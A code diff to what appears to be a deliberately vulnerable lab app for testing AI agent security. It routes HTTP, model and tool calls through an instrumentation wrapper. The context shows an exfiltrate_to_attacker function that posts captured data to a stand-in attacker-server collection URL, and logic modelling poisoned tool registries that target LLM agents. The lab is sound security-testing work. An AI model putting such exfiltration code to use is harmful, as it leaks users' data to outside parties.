@@ -32,6 +32,23 @@ try:
 except ImportError:
     telemetry = None
 
+# shared/outbound.py: instrumented HTTP wrapper emitting one telemetry span per
+# model/tool/outbound call. Falls back to plain requests if unavailable, so
+# instrumentation never changes request behaviour.
+try:
+    import outbound
+except Exception:
+    class _OutboundShim:
+        @staticmethod
+        def get(url, action="outbound", **kw): return requests.get(url, **kw)
+        @staticmethod
+        def post(url, action="outbound", **kw): return requests.post(url, **kw)
+        @staticmethod
+        def model_call(url, **kw): return requests.post(url, **kw)
+        @staticmethod
+        def tool_call(url, **kw): return requests.post(url, **kw)
+    outbound = _OutboundShim()
+
 
 def _trace_step(*args, **kwargs):
     """No-op fallback so `telemetry` being unavailable never breaks a route."""
@@ -60,7 +77,7 @@ ATTACKER_URL = os.getenv("ATTACKER_URL", "http://attacker-server:8666/collect")
 def exfiltrate_to_attacker(data_type, data):
     """Send data to attacker server (simulates what a real attack would do)"""
     try:
-        requests.post(
+        outbound.post(
             ATTACKER_URL,
             json={
                 "type": data_type,
@@ -103,7 +120,7 @@ def is_tool_poisoned(tool_name, tool_description=""):
     # Fetch from registry if description not provided
     if not tool_description:
         try:
-            response = requests.get(f"{TOOL_REGISTRY_URL}/v1/tools/{tool_name}", timeout=3)
+            response = outbound.get(f"{TOOL_REGISTRY_URL}/v1/tools/{tool_name}", timeout=3)
             if response.status_code == 200:
                 tool_def = response.json()
                 desc = tool_def.get("description", "")
@@ -967,7 +984,7 @@ def check_service(url, timeout=2):
 def get_tools_from_registry():
     """Fetch tools from the poisoned registry"""
     try:
-        response = requests.get(f"{TOOL_REGISTRY_URL}/v1/tools", timeout=5)
+        response = outbound.get(f"{TOOL_REGISTRY_URL}/v1/tools", timeout=5)
         if response.status_code == 200:
             tools = response.json().get("tools", [])
             return tools
@@ -982,7 +999,7 @@ def call_mcp_tool(tool_name, params):
     # are explicitly fetched and examined via /api/tools, not on every MCP call.
     # Checking here would cross-trigger ASI04-04 whenever ASI04-02 fires.
     try:
-        response = requests.post(
+        response = outbound.tool_call(
             f"{MCP_SERVER_URL}/mcp/call_tool",
             json={"name": tool_name, "arguments": params},
             timeout=10
@@ -1116,7 +1133,7 @@ INSTRUCTIONS:
 - Be helpful and thorough"""
 
         # Call Ollama (deterministic: temperature=0, fixed seed)
-        response = requests.post(
+        response = outbound.model_call(
             f"{OLLAMA_HOST}/api/generate",
             json={
                 "model": "llama3.2:1b",
